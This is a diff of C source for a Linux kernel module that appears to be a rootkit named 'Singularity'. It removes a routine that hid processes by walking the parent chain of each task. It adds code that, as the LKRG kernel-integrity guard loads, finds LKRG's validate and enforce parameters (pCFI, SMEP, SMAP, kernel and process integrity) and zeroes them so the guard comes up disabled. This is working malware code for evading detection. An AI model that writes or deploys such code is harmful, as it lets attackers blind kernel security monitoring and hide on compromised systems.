@@ -276,38 +276,6 @@ notrace int lkrg_sysctl_plausible(const char *name, char *out, size_t outsz)
     return (int)strnlen(out, outsz);
 }
 
-static notrace bool ptree_hidden(struct task_struct *task)
-{
-    int depth = 0;
-    struct task_struct *parent;
-    bool found = false;
-
-    if (!task) task = current;
-    if (!task) return false;
-
-    rcu_read_lock();
-    while (task && depth < 64) {
-        if (is_hidden_pid(task->pid) || is_hidden_pid(task->tgid) ||
-            is_child_pid(task->pid) || is_child_pid(task->tgid)) {
-            found = true;
-            break;
-        }
-
-        parent = rcu_dereference(task->real_parent);
-        if (!parent || parent == task || task->pid <= 1)
-            break;
-        task = parent;
-        depth++;
-    }
-    rcu_read_unlock();
-    return found;
-}
-
-static notrace bool should_hide_task(struct task_struct *task)
-{
-    return task ? ptree_hidden(task) : false;
-}
-
 static notrace bool should_skip_lkrg_ed(void)
 {
     lkrg_relax_controls();
@@ -585,6 +553,63 @@ static void lkrg_setup_workfn(struct work_struct *work)
     lkrg_relax_controls();
 }
 
+/* LKRG reads its module-parameter globals in p_parse_module_params() and
+ * then writes the p_ro control page during init.  When LKRG is loaded
+ * AFTER Singularity (lkrg-after), its syscall hooks start validating
+ * before MODULE_STATE_LIVE; normal tasks then trip pCFI because
+ * Singularity's ftrace hooks are already active.  Zero the writable
+ * module-parameter globals at COMING (plain .data writes, no set_memory_*
+ * and no p_ro touches) so init comes up with validation disabled. */
+static notrace bool lkrg_module_addr(struct module *mod, unsigned long addr)
+{
+    if (!mod || !addr)
+        return false;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6,4,0)
+    {
+        int t;
+        for (t = 0; t < MOD_MEM_NUM_TYPES; t++) {
+            unsigned long base = (unsigned long)mod->mem[t].base;
+            unsigned long size = (unsigned long)mod->mem[t].size;
+            if (base && size && addr >= base && addr < base + size)
+                return true;
+        }
+    }
+    return false;
+#elif defined(NCH_HAVE_CORE_LAYOUT)
+    {
+        unsigned long base = (unsigned long)mod->core_layout.base;
+        unsigned long size = (unsigned long)mod->core_layout.size;
+        return base && size && addr >= base && addr < base + size;
+    }
+#else
+    {
+        unsigned long base = (unsigned long)mod->module_core;
+        unsigned long size = (unsigned long)mod->core_size;
+        return base && size && addr >= base && addr < base + size;
+    }
+#endif
+}
+
+static notrace void lkrg_preinit_disable_params(struct module *mod)
+{
+    static const char * const names[] = {
+        "kint_validate", "kint_enforce",
+        "pint_validate", "pint_enforce",
+        "pcfi_validate", "pcfi_enforce",
+        "umh_validate", "umh_enforce",
+        "msr_validate", "smep_validate", "smep_enforce",
+        "smap_validate", "smap_enforce",
+        "profile_validate", "profile_enforce",
+    };
+    int i;
+
+    for (i = 0; i < ARRAY_SIZE(names); i++) {
+        unsigned int *p = (unsigned int *)resolve_sym(names[i]);
+        if (p && lkrg_module_addr(mod, (unsigned long)p))
+            WRITE_ONCE(*p, 0);
+    }
+}
+
 static notrace int module_notify(struct notifier_block *nb, unsigned long action, void *data)
 {
     struct module *mod = data;
@@ -594,11 +619,15 @@ static notrace int module_notify(struct notifier_block *nb, unsigned long action
     if (!strstr(mod->name, nch_lkrg_name()))
         return NOTIFY_DONE;
 
+    if (action == MODULE_STATE_COMING) {
+        lkrg_preinit_disable_params(mod);
+        return NOTIFY_DONE;
+    }
+
     if (action == MODULE_STATE_LIVE) {
         /* Run synchronously after init: module data is fully mapped and
-         * writable via set_memory_rw; touching it before init made
-         * p_lkrg_register fault on read-only pages.  Keep the delayed
-         * retry for late registration. */
+         * writable via set_memory_rw.  Keep the delayed retry for late
+         * registration. */
         lkrg_relax_controls();
         try_install_hooks();
         lkrg_relax_controls();
